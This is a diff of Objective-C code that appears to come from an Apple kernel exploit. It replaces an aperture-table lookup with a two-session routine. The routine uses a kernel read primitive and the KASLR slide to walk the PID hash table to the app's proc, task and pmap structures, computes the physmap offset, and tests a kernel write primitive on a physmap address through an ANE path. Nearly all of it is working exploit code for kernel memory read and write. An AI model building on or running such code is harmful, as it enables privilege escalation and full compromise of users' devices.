@@ -5017,56 +5017,129 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     break;
                 }
             }
-            // ===== FAST PATH: aperture table shortcut =====
-            // Read apertureCount + apertureTable from the kernel image
-            // (2 retargets).  This avoids the hash-chain walk (12
-            // retargets) that always exceeded the ~25-op ANE budget.
-            uint64_t apCountAddr = target->apertureCountPointer + self.slide;
-            uint64_t apTableAddr = target->apertureTablePointer + self.slide;
-            uint64_t apCount = 0, apTable = 0;
-            if (!readWord(apCountAddr, &apCount,
-                          @"aperture count")) break;
-            if (!readWord(apTableAddr, &apTable,
-                          @"aperture table pointer")) break;
-            apTable = SocketPreflightPointer(apTable);
+            // ===== TWO-SESSION STRATEGY =====
+            // Session 1 (this one): hash walk → find proc (~18 ops)
+            // Session 2 (new KBULK):  pmap walk + aperture test (~11 ops)
+            // The H18 redirect is cached after session 1, so session 2's
+            // begin costs only 5 ops instead of 13.  Neither session
+            // exceeds 18 ops — safely within the 22-27 ANE budget.
+
+            // --- SESSION 1: hash walk to find proc ---
+            uint64_t descriptor = 0;
+            if (!readWord(target->pidHashDescriptor + self.slide,
+                          &descriptor, @"process hash descriptor")) break;
+            unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
             [self emit:[NSString stringWithFormat:
-                @"APERTURE_TABLE count=%llu table=%@",
-                (unsigned long long)apCount, Hex64(apTable)]];
-            if (apCount == 0 || apCount > 64 ||
-                !IsSocketPreflightPointer(apTable)) {
-                failure = @"aperture table has invalid count or pointer";
+                @"PIDHASH descriptor=%@ shift=%u pid=%d",
+                Hex64(descriptor), shift, getpid()]];
+            if (shift < 32 || shift > 63) {
+                failure = @"process hash descriptor has an invalid shift";
                 break;
             }
-            uint64_t apPhysBase = 0, apLength = 0, apVirtBase = 0;
-            if (!readWord(apTable, &apPhysBase,
-                          @"aperture entry phys base") ||
-                !readWord(apTable + 8, &apLength,
-                          @"aperture entry length") ||
-                !readWord(apTable + 16, &apVirtBase,
-                          @"aperture entry virt base")) break;
-            apVirtBase = SocketPreflightPointer(apVirtBase);
+            uint64_t mask = UINT64_MAX >> shift;
+            uint64_t hashTable =
+                descriptor | UINT64_C(0x00ff000000000000);
+            uint64_t index = SocketPIDHash((uint32_t)getpid()) & mask;
             [self emit:[NSString stringWithFormat:
-                @"APERTURE_ENTRY[0] phys=%@ len=%@ virt=%@",
-                Hex64(apPhysBase), Hex64(apLength), Hex64(apVirtBase)]];
-            if (!apPhysBase || !apLength || !apVirtBase ||
-                !IsSocketPreflightPointer(apVirtBase)) {
-                failure = @"first aperture entry has invalid data";
+                @"PIDHASH mask=%@ table=%@ idx=%llu bucket=%@",
+                Hex64(mask), Hex64(hashTable),
+                (unsigned long long)index,
+                Hex64(hashTable + index * 8)]];
+            if (mask < 7 || mask > UINT32_MAX ||
+                (mask & (mask + 1)) != 0 ||
+                !IsSocketPreflightPointer(hashTable) ||
+                (hashTable & 7) != 0 ||
+                index + 5 > mask) {
+                failure = @"process hash bucket is outside its guarded table";
                 break;
             }
-            int64_t physToVirtDelta = (int64_t)(apVirtBase - apPhysBase);
+            uint64_t rawLink = 0;
+            if (!readWord(hashTable + index * 8, &rawLink,
+                          @"process hash bucket")) break;
+            for (unsigned depth = 0; depth < 16 && rawLink; ++depth) {
+                uint64_t link = SocketPreflightPointer(rawLink);
+                if (!IsSocketPreflightPointer(link) ||
+                    (link & 7) != 0 || link < 0x20)
+                    break;
+                uint64_t pidWord = 0;
+                if (!readWord(link + 0x18, &pidWord,
+                              @"process hash PID")) break;
+                if ((uint32_t)pidWord == (uint32_t)getpid()) {
+                    uint64_t TPtr = 0, procPtr = 0;
+                    if (!readPointer(link + 0x10, &TPtr,
+                                     @"hash cell T pointer") ||
+                        !readPointer(TPtr + 0x20, &procPtr,
+                                     @"hash cell proc pointer"))
+                        break;
+                    selfProc = procPtr;
+                    break;
+                }
+                if (!readWord(link, &rawLink,
+                              @"process hash collision link")) break;
+            }
+            if (!selfProc) {
+                failure = failure ?: @"app PID is absent from its process hash bucket";
+                break;
+            }
             [self emit:[NSString stringWithFormat:
-                @"PHYSMAP_DELTA physToVirtDelta=%@",
-                Hex64((uint64_t)physToVirtDelta)]];
+                @"SESSION1_PROC selfProc=%@", Hex64(selfProc)]];
+
+            // --- End session 1, cooldown, start session 2 ---
+            {
+                NSError *endErr = nil;
+                [self endBulkReadSessionWithError:&endErr];
+                bulkActive = NO;
+            }
+            [self emit:@"SESSION1_END starting 3s cooldown before session 2"];
+            usleep(3000000);
+
+            {
+                NSError *bulkErr2 = nil;
+                if ([self beginBulkReadSessionWithError:&bulkErr2]) {
+                    bulkActive = YES;
+                    [self emit:@"SESSION2_BEGIN bulk read session 2 active"];
+                } else {
+                    failure = [NSString stringWithFormat:
+                        @"session 2 KBULK begin failed: %@",
+                        bulkErr2.localizedDescription ?: @"unknown"];
+                    break;
+                }
+            }
+
+            // --- SESSION 2: pmap walk + aperture test ---
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            uint64_t rootVA = 0, rootPA = 0;
+            if (!readPointer(selfProc + 0x18, &procRO,
+                             @"process read-only data") ||
+                !readPointer(procRO + 0x8, &task, @"app task") ||
+                !readPointer(task + 0x28, &map, @"app map") ||
+                !readPointer(map + 0x58, &pmap, @"app pmap") ||
+                !readWord(pmap, &rootVA, @"app page-table root") ||
+                !readWord(pmap + 8, &rootPA,
+                          @"app physical page-table root")) break;
+            rootVA = SocketPreflightPointer(rootVA);
+            [self emit:[NSString stringWithFormat:
+                @"SESSION2_PMAP procRO=%@ task=%@ map=%@ pmap=%@ rootVA=%@ rootPA=%@",
+                Hex64(procRO), Hex64(task), Hex64(map),
+                Hex64(pmap), Hex64(rootVA), Hex64(rootPA)]];
+            if (!IsSocketPreflightPointer(rootVA) || !rootPA ||
+                (rootVA & pageMask) != (rootPA & pageMask)) {
+                failure = @"app page-table root has an invalid aperture offset";
+                break;
+            }
+            int64_t physToVirtDelta = (int64_t)(rootVA - rootPA);
+            [self emit:[NSString stringWithFormat:
+                @"PHYSMAP_DELTA physToVirtDelta=%@ rootVA=%@ rootPA=%@",
+                Hex64((uint64_t)physToVirtDelta),
+                Hex64(rootVA), Hex64(rootPA)]];
 
             // CRITICAL TEST: can H18 ANE write to physmap addresses?
-            // Use the first aperture entry's virtual base. kmax64 noop
-            // (val=0, MAX(current,0)=current) so no data corruption.
             [self emit:[NSString stringWithFormat:
                 @"APERTURE_WRITE_TEST addr=%@ (noop kmax val=0)",
-                Hex64(apVirtBase)]];
+                Hex64(rootVA)]];
             {
                 NSError *apTestErr = nil;
-                BOOL apTestOK = [self write64MaxAtAddress:apVirtBase
+                BOOL apTestOK = [self write64MaxAtAddress:rootVA
                                                     value:0
                                                     error:&apTestErr];
                 [self emit:[NSString stringWithFormat:
@@ -5082,8 +5155,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
             // ===== PROBE MODE =====
             [self emit:[NSString stringWithFormat:
-                @"APERTURE_PROBE_PASS physToVirtDelta=%@ apVirtBase=%@",
-                Hex64((uint64_t)physToVirtDelta), Hex64(apVirtBase)]];
+                @"APERTURE_PROBE_PASS physToVirtDelta=%@ selfProc=%@ pmap=%@",
+                Hex64((uint64_t)physToVirtDelta), Hex64(selfProc),
+                Hex64(pmap)]];
             if (bulkActive) {
                 NSError *endErr = nil;
                 [self endBulkReadSessionWithError:&endErr];
